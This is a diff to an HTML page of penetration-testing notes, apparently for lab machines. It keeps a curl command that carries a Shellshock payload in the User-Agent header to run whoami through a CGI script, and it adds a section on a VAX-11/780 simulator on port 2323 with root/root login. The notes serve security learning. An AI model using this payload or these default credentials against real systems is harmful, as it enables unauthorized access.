@@ -31,9 +31,12 @@
                 <p>In case we found any script located in the /cgi-bin directory we should test the following to check if the system is vulnerable</p>
                 <pre><code class="language-bash">curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/whoami' bash -s :'' http://10.129.205.27/cgi-bin/access.cgi</code></pre>
                 <p>Remember that shellshock is only exploitable if the server uses CGI, that CGI executes bash, bash is old and the server pass the http headers to environment variables</p>
+            </ul>
 
-                 
-
+            <h2>VAX 11/780 simulator DZ device (2323 port)</h2>
+            <ul>
+                <p>A VAX-11/780 simulator is software that mimics the hardware of Digital Equipment Corporation's (DEC) VAX-11/780 32-bit superminicomputer so you can run its original operating systems and software on a modern computer</p>
+                <p>In order to login inside this emulator just use the <b>root</b> user also as password</p>
             </ul>
         </div>
     </div>
